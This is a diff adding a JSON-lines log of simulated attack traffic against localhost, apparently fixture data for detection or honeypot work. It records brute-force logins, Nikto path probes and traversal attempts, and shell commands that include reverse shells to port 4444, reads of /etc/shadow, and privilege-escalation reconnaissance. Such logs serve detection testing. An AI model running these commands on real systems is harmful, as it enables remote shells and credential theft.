@@ -1,0 +1,136 @@
+{"ts": "2026-12-30T18:18:48", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 35618, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "admin", "success": false}
+{"ts": "2026-12-30T18:18:48", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 35624, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "admin", "success": false}
+{"ts": "2026-12-30T18:18:48", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 35640, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "admin", "success": true}
+{"ts": "2026-12-30T18:18:48", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 35646, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "admin", "success": false}
+{"ts": "2026-12-30T18:18:48", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 35660, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "admin", "success": false}
+{"ts": "2026-12-30T18:18:48", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 35672, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "admin", "success": false}
+{"ts": "2026-12-30T18:18:48", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 35688, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "admin", "success": false}
+{"ts": "2026-12-30T18:18:48", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 35698, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "root", "success": false}
+{"ts": "2026-12-30T18:18:48", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 35708, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "root", "success": false}
+{"ts": "2026-12-30T18:18:48", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 35716, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "root", "success": false}
+{"ts": "2026-12-30T18:18:48", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 35730, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "root", "success": true}
+{"ts": "2026-12-30T18:18:48", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 35734, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "root", "success": false}
+{"ts": "2026-12-30T18:18:48", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 35748, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "root", "success": false}
+{"ts": "2026-12-30T18:18:48", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 35754, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "root", "success": false}
+{"ts": "2026-12-30T18:18:48", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 35768, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "deploy", "success": false}
+{"ts": "2026-12-30T18:18:48", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 35784, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "deploy", "success": false}
+{"ts": "2026-12-30T18:18:48", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 35792, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "deploy", "success": false}
+{"ts": "2026-12-30T18:18:48", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 35806, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "deploy", "success": false}
+{"ts": "2026-12-30T18:18:48", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 35816, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "deploy", "success": false}
+{"ts": "2026-12-30T18:18:48", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 35822, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "deploy", "success": false}
+{"ts": "2026-12-30T18:18:48", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 35836, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "deploy", "success": false}
+{"ts": "2026-12-30T18:18:48", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 35838, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "test", "success": false}
+{"ts": "2026-12-30T18:18:48", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 35840, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "test", "success": false}
+{"ts": "2026-12-30T18:18:48", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 35848, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "test", "success": false}
+{"ts": "2026-12-30T18:18:48", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 35850, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "test", "success": false}
+{"ts": "2026-12-30T18:18:48", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 35860, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "test", "success": false}
+{"ts": "2026-12-30T18:18:48", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 35864, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "test", "success": false}
+{"ts": "2026-12-30T18:18:48", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 35870, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "test", "success": false}
+{"ts": "2026-12-30T18:18:48", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 35872, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "guest", "success": false}
+{"ts": "2026-12-30T18:18:48", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 35886, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "guest", "success": false}
+{"ts": "2026-12-30T18:18:48", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 35902, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "guest", "success": false}
+{"ts": "2026-12-30T18:18:48", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 35916, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "guest", "success": false}
+{"ts": "2026-12-30T18:18:48", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 35930, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "guest", "success": false}
+{"ts": "2026-12-30T18:18:48", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 35944, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "guest", "success": false}
+{"ts": "2026-12-30T18:18:48", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 35952, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "guest", "success": false}
+{"ts": "2026-12-30T18:18:48", "event": "http_request", "source_ip": "127.0.0.1", "source_port": 35966, "method": "GET", "path": "/admin", "user_agent": "Nikto/2.5.0"}
+{"ts": "2026-12-30T18:18:48", "event": "http_request", "source_ip": "127.0.0.1", "source_port": 35978, "method": "GET", "path": "/phpmyadmin", "user_agent": "Nikto/2.5.0"}
+{"ts": "2026-12-30T18:18:48", "event": "http_request", "source_ip": "127.0.0.1", "source_port": 35988, "method": "GET", "path": "/.env", "user_agent": "Nikto/2.5.0"}
+{"ts": "2026-12-30T18:18:48", "event": "http_request", "source_ip": "127.0.0.1", "source_port": 36000, "method": "GET", "path": "/wp-login.php", "user_agent": "Nikto/2.5.0"}
+{"ts": "2026-12-30T18:18:48", "event": "http_request", "source_ip": "127.0.0.1", "source_port": 36006, "method": "GET", "path": "/etc/passwd", "user_agent": "Nikto/2.5.0"}
+{"ts": "2026-12-30T18:18:48", "event": "http_request", "source_ip": "127.0.0.1", "source_port": 36016, "method": "GET", "path": "/server-status", "user_agent": "Nikto/2.5.0"}
+{"ts": "2026-12-30T18:18:48", "event": "http_request", "source_ip": "127.0.0.1", "source_port": 36030, "method": "GET", "path": "/actuator/env", "user_agent": "Nikto/2.5.0"}
+{"ts": "2026-12-30T18:18:48", "event": "http_request", "source_ip": "127.0.0.1", "source_port": 36040, "method": "GET", "path": "/.git/config", "user_agent": "Nikto/2.5.0"}
+{"ts": "2026-12-30T18:18:48", "event": "http_request", "source_ip": "127.0.0.1", "source_port": 36054, "method": "GET", "path": "/backup.zip", "user_agent": "Nikto/2.5.0"}
+{"ts": "2026-12-30T18:18:48", "event": "http_request", "source_ip": "127.0.0.1", "source_port": 36070, "method": "GET", "path": "/shell.php", "user_agent": "Nikto/2.5.0"}
+{"ts": "2026-12-30T18:18:48", "event": "http_request", "source_ip": "127.0.0.1", "source_port": 36074, "method": "GET", "path": "/cgi-bin/test.cgi", "user_agent": "Nikto/2.5.0"}
+{"ts": "2026-12-30T18:18:48", "event": "http_request", "source_ip": "127.0.0.1", "source_port": 36078, "method": "GET", "path": "/console", "user_agent": "Nikto/2.5.0"}
+{"ts": "2026-12-30T18:18:48", "event": "shell_command", "source_ip": "127.0.0.1", "source_port": 36080, "method": "POST", "path": "/shell", "user_agent": "curl/7.81.0", "command": "id"}
+{"ts": "2026-12-30T18:18:48", "event": "shell_command", "source_ip": "127.0.0.1", "source_port": 36086, "method": "POST", "path": "/shell", "user_agent": "curl/7.81.0", "command": "uname -a"}
+{"ts": "2026-12-30T18:18:48", "event": "shell_command", "source_ip": "127.0.0.1", "source_port": 36092, "method": "POST", "path": "/shell", "user_agent": "curl/7.81.0", "command": "cat /etc/passwd"}
+{"ts": "2026-12-30T18:18:48", "event": "shell_command", "source_ip": "127.0.0.1", "source_port": 36094, "method": "POST", "path": "/shell", "user_agent": "curl/7.81.0", "command": "bash -i >& /dev/tcp/127.0.0.1/4444 0>&1"}
+{"ts": "2026-12-30T18:18:48", "event": "shell_command", "source_ip": "127.0.0.1", "source_port": 36102, "method": "POST", "path": "/shell", "user_agent": "curl/7.81.0", "command": "nc -e /bin/sh 127.0.0.1 4444"}
+{"ts": "2026-12-30T18:18:48", "event": "shell_command", "source_ip": "127.0.0.1", "source_port": 36104, "method": "POST", "path": "/shell", "user_agent": "curl/7.81.0", "command": "sudo -l"}
+{"ts": "2026-12-30T18:18:48", "event": "shell_command", "source_ip": "127.0.0.1", "source_port": 36108, "method": "POST", "path": "/shell", "user_agent": "curl/7.81.0", "command": "find / -perm -4000 -type f 2>/dev/null"}
+{"ts": "2026-12-30T18:18:48", "event": "shell_command", "source_ip": "127.0.0.1", "source_port": 36116, "method": "POST", "path": "/shell", "user_agent": "curl/7.81.0", "command": "cat /etc/shadow"}
+{"ts": "2026-12-30T18:18:48", "event": "shell_command", "source_ip": "127.0.0.1", "source_port": 36132, "method": "POST", "path": "/shell", "user_agent": "curl/7.81.0", "command": "crontab -l"}
+{"ts": "2026-12-30T18:18:48", "event": "shell_command", "source_ip": "127.0.0.1", "source_port": 36140, "method": "POST", "path": "/shell", "user_agent": "curl/7.81.0", "command": "ls -la /root"}
+{"ts": "2026-12-30T18:18:49", "event": "upload", "source_ip": "127.0.0.1", "source_port": 36146, "method": "POST", "path": "/upload", "user_agent": "curl/7.81.0", "bytes": 4194304}
+{"ts": "2026-12-30T18:18:49", "event": "upload", "source_ip": "127.0.0.1", "source_port": 36148, "method": "POST", "path": "/upload", "user_agent": "curl/7.81.0", "bytes": 4194304}
+{"ts": "2026-12-30T18:18:49", "event": "upload", "source_ip": "127.0.0.1", "source_port": 36152, "method": "POST", "path": "/upload", "user_agent": "curl/7.81.0", "bytes": 4194304}
+{"ts": "2026-12-30T18:19:03", "event": "http_request", "source_ip": "127.0.0.1", "source_port": 48524, "method": "GET", "path": "/admin", "user_agent": "Nikto/2.5.0"}
+{"ts": "2026-12-30T18:19:03", "event": "http_request", "source_ip": "127.0.0.1", "source_port": 48526, "method": "GET", "path": "/phpmyadmin", "user_agent": "Nikto/2.5.0"}
+{"ts": "2026-12-30T18:19:03", "event": "http_request", "source_ip": "127.0.0.1", "source_port": 48534, "method": "GET", "path": "/.env", "user_agent": "Nikto/2.5.0"}
+{"ts": "2026-12-30T18:19:04", "event": "http_request", "source_ip": "127.0.0.1", "source_port": 48546, "method": "GET", "path": "/wp-login.php", "user_agent": "Nikto/2.5.0"}
+{"ts": "2026-12-30T18:19:04", "event": "http_request", "source_ip": "127.0.0.1", "source_port": 48558, "method": "GET", "path": "/etc/passwd", "user_agent": "Nikto/2.5.0"}
+{"ts": "2026-12-30T18:19:04", "event": "http_request", "source_ip": "127.0.0.1", "source_port": 48570, "method": "GET", "path": "/server-status", "user_agent": "Nikto/2.5.0"}
+{"ts": "2026-12-30T18:19:04", "event": "http_request", "source_ip": "127.0.0.1", "source_port": 48576, "method": "GET", "path": "/actuator/env", "user_agent": "Nikto/2.5.0"}
+{"ts": "2026-12-30T18:19:04", "event": "http_request", "source_ip": "127.0.0.1", "source_port": 48582, "method": "GET", "path": "/.git/config", "user_agent": "Nikto/2.5.0"}
+{"ts": "2026-12-30T18:19:04", "event": "http_request", "source_ip": "127.0.0.1", "source_port": 48588, "method": "GET", "path": "/backup.zip", "user_agent": "Nikto/2.5.0"}
+{"ts": "2026-12-30T18:19:04", "event": "http_request", "source_ip": "127.0.0.1", "source_port": 48594, "method": "GET", "path": "/shell.php", "user_agent": "Nikto/2.5.0"}
+{"ts": "2026-12-30T18:19:04", "event": "http_request", "source_ip": "127.0.0.1", "source_port": 48598, "method": "GET", "path": "/cgi-bin/test.cgi", "user_agent": "Nikto/2.5.0"}
+{"ts": "2026-12-30T18:19:04", "event": "http_request", "source_ip": "127.0.0.1", "source_port": 48610, "method": "GET", "path": "/console", "user_agent": "Nikto/2.5.0"}
+{"ts": "2026-12-30T18:19:04", "event": "http_request", "source_ip": "127.0.0.1", "source_port": 48626, "method": "GET", "path": "/../../etc/passwd", "user_agent": "Nikto/2.5.0"}
+{"ts": "2026-12-30T18:19:04", "event": "http_request", "source_ip": "127.0.0.1", "source_port": 48636, "method": "GET", "path": "/static/../../../../etc/shadow", "user_agent": "Nikto/2.5.0"}
+{"ts": "2026-12-30T18:19:22", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 37206, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "admin", "success": false}
+{"ts": "2026-12-30T18:19:22", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 37222, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "admin", "success": false}
+{"ts": "2026-12-30T18:19:22", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 37228, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "admin", "success": true}
+{"ts": "2026-12-30T18:19:22", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 37232, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "admin", "success": false}
+{"ts": "2026-12-30T18:19:22", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 37236, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "admin", "success": false}
+{"ts": "2026-12-30T18:19:22", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 37244, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "admin", "success": false}
+{"ts": "2026-12-30T18:19:22", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 37252, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "admin", "success": false}
+{"ts": "2026-12-30T18:19:22", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 37266, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "root", "success": false}
+{"ts": "2026-12-30T18:19:22", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 37270, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "root", "success": false}
+{"ts": "2026-12-30T18:19:22", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 37282, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "root", "success": false}
+{"ts": "2026-12-30T18:19:22", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 37296, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "root", "success": true}
+{"ts": "2026-12-30T18:19:22", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 37302, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "root", "success": false}
+{"ts": "2026-12-30T18:19:22", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 37314, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "root", "success": false}
+{"ts": "2026-12-30T18:19:22", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 37326, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "root", "success": false}
+{"ts": "2026-12-30T18:19:22", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 37334, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "deploy", "success": false}
+{"ts": "2026-12-30T18:19:22", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 37344, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "deploy", "success": false}
+{"ts": "2026-12-30T18:19:22", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 37348, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "deploy", "success": false}
+{"ts": "2026-12-30T18:19:22", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 37352, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "deploy", "success": false}
+{"ts": "2026-12-30T18:19:22", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 37362, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "deploy", "success": false}
+{"ts": "2026-12-30T18:19:22", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 37364, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "deploy", "success": false}
+{"ts": "2026-12-30T18:19:22", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 37368, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "deploy", "success": false}
+{"ts": "2026-12-30T18:19:22", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 37382, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "test", "success": false}
+{"ts": "2026-12-30T18:19:22", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 37390, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "test", "success": false}
+{"ts": "2026-12-30T18:19:22", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 37398, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "test", "success": false}
+{"ts": "2026-12-30T18:19:22", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 37404, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "test", "success": false}
+{"ts": "2026-12-30T18:19:22", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 37416, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "test", "success": false}
+{"ts": "2026-12-30T18:19:22", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 37428, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "test", "success": false}
+{"ts": "2026-12-30T18:19:22", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 37442, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "test", "success": false}
+{"ts": "2026-12-30T18:19:22", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 37456, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "guest", "success": false}
+{"ts": "2026-12-30T18:19:22", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 37472, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "guest", "success": false}
+{"ts": "2026-12-30T18:19:22", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 37480, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "guest", "success": false}
+{"ts": "2026-12-30T18:19:22", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 37494, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "guest", "success": false}
+{"ts": "2026-12-30T18:19:22", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 37504, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "guest", "success": false}
+{"ts": "2026-12-30T18:19:22", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 37510, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "guest", "success": false}
+{"ts": "2026-12-30T18:19:22", "event": "login_attempt", "source_ip": "127.0.0.1", "source_port": 37526, "method": "POST", "path": "/login", "user_agent": "curl/7.81.0", "user": "guest", "success": false}
+{"ts": "2026-12-30T18:19:22", "event": "http_request", "source_ip": "127.0.0.1", "source_port": 37534, "method": "GET", "path": "/admin", "user_agent": "Nikto/2.5.0"}
+{"ts": "2026-12-30T18:19:22", "event": "http_request", "source_ip": "127.0.0.1", "source_port": 37544, "method": "GET", "path": "/phpmyadmin", "user_agent": "Nikto/2.5.0"}
+{"ts": "2026-12-30T18:19:22", "event": "http_request", "source_ip": "127.0.0.1", "source_port": 37552, "method": "GET", "path": "/.env", "user_agent": "Nikto/2.5.0"}
+{"ts": "2026-12-30T18:19:22", "event": "http_request", "source_ip": "127.0.0.1", "source_port": 37562, "method": "GET", "path": "/wp-login.php", "user_agent": "Nikto/2.5.0"}
+{"ts": "2026-12-30T18:19:22", "event": "http_request", "source_ip": "127.0.0.1", "source_port": 37568, "method": "GET", "path": "/etc/passwd", "user_agent": "Nikto/2.5.0"}
+{"ts": "2026-12-30T18:19:22", "event": "http_request", "source_ip": "127.0.0.1", "source_port": 37570, "method": "GET", "path": "/server-status", "user_agent": "Nikto/2.5.0"}
+{"ts": "2026-12-30T18:19:22", "event": "http_request", "source_ip": "127.0.0.1", "source_port": 37580, "method": "GET", "path": "/actuator/env", "user_agent": "Nikto/2.5.0"}
+{"ts": "2026-12-30T18:19:22", "event": "http_request", "source_ip": "127.0.0.1", "source_port": 37588, "method": "GET", "path": "/.git/config", "user_agent": "Nikto/2.5.0"}
+{"ts": "2026-12-30T18:19:22", "event": "http_request", "source_ip": "127.0.0.1", "source_port": 37592, "method": "GET", "path": "/backup.zip", "user_agent": "Nikto/2.5.0"}
+{"ts": "2026-12-30T18:19:22", "event": "http_request", "source_ip": "127.0.0.1", "source_port": 37602, "method": "GET", "path": "/shell.php", "user_agent": "Nikto/2.5.0"}
+{"ts": "2026-12-30T18:19:22", "event": "http_request", "source_ip": "127.0.0.1", "source_port": 37616, "method": "GET", "path": "/cgi-bin/test.cgi", "user_agent": "Nikto/2.5.0"}
+{"ts": "2026-12-30T18:19:22", "event": "http_request", "source_ip": "127.0.0.1", "source_port": 37624, "method": "GET", "path": "/console", "user_agent": "Nikto/2.5.0"}
+{"ts": "2026-12-30T18:19:22", "event": "http_request", "source_ip": "127.0.0.1", "source_port": 37628, "method": "GET", "path": "/../../etc/passwd", "user_agent": "Nikto/2.5.0"}
+{"ts": "2026-12-30T18:19:22", "event": "http_request", "source_ip": "127.0.0.1", "source_port": 37638, "method": "GET", "path": "/static/../../../../etc/shadow", "user_agent": "Nikto/2.5.0"}
+{"ts": "2026-12-30T18:19:22", "event": "shell_command", "source_ip": "127.0.0.1", "source_port": 37642, "method": "POST", "path": "/shell", "user_agent": "curl/7.81.0", "command": "id"}
+{"ts": "2026-12-30T18:19:22", "event": "shell_command", "source_ip": "127.0.0.1", "source_port": 37654, "method": "POST", "path": "/shell", "user_agent": "curl/7.81.0", "command": "uname -a"}
+{"ts": "2026-12-30T18:19:22", "event": "shell_command", "source_ip": "127.0.0.1", "source_port": 37662, "method": "POST", "path": "/shell", "user_agent": "curl/7.81.0", "command": "cat /etc/passwd"}
+{"ts": "2026-12-30T18:19:22", "event": "shell_command", "source_ip": "127.0.0.1", "source_port": 37668, "method": "POST", "path": "/shell", "user_agent": "curl/7.81.0", "command": "bash -i >& /dev/tcp/127.0.0.1/4444 0>&1"}
+{"ts": "2026-12-30T18:19:22", "event": "shell_command", "source_ip": "127.0.0.1", "source_port": 37676, "method": "POST", "path": "/shell", "user_agent": "curl/7.81.0", "command": "nc -e /bin/sh 127.0.0.1 4444"}
+{"ts": "2026-12-30T18:19:22", "event": "shell_command", "source_ip": "127.0.0.1", "source_port": 37682, "method": "POST", "path": "/shell", "user_agent": "curl/7.81.0", "command": "sudo -l"}
+{"ts": "2026-12-30T18:19:22", "event": "shell_command", "source_ip": "127.0.0.1", "source_port": 37692, "method": "POST", "path": "/shell", "user_agent": "curl/7.81.0", "command": "find / -perm -4000 -type f 2>/dev/null"}
+{"ts": "2026-12-30T18:19:22", "event": "shell_command", "source_ip": "127.0.0.1", "source_port": 37702, "method": "POST", "path": "/shell", "user_agent": "curl/7.81.0", "command": "cat /etc/shadow"}
+{"ts": "2026-12-30T18:19:22", "event": "shell_command", "source_ip": "127.0.0.1", "source_port": 37710, "method": "POST", "path": "/shell", "user_agent": "curl/7.81.0", "command": "crontab -l"}
+{"ts": "2026-12-30T18:19:22", "event": "shell_command", "source_ip": "127.0.0.1", "source_port": 37726, "method": "POST", "path": "/shell", "user_agent": "curl/7.81.0", "command": "ls -la /root"}
+{"ts": "2026-12-30T18:19:22", "event": "upload", "source_ip": "127.0.0.1", "source_port": 37742, "method": "POST", "path": "/upload", "user_agent": "curl/7.81.0", "bytes": 4194304}
+{"ts": "2026-12-30T18:19:23", "event": "upload", "source_ip": "127.0.0.1", "source_port": 37756, "method": "POST", "path": "/upload", "user_agent": "curl/7.81.0", "bytes": 4194304}
+{"ts": "2026-12-30T18:19:23", "event": "upload", "source_ip": "127.0.0.1", "source_port": 37762, "method": "POST", "path": "/upload", "user_agent": "curl/7.81.0", "bytes": 4194304}
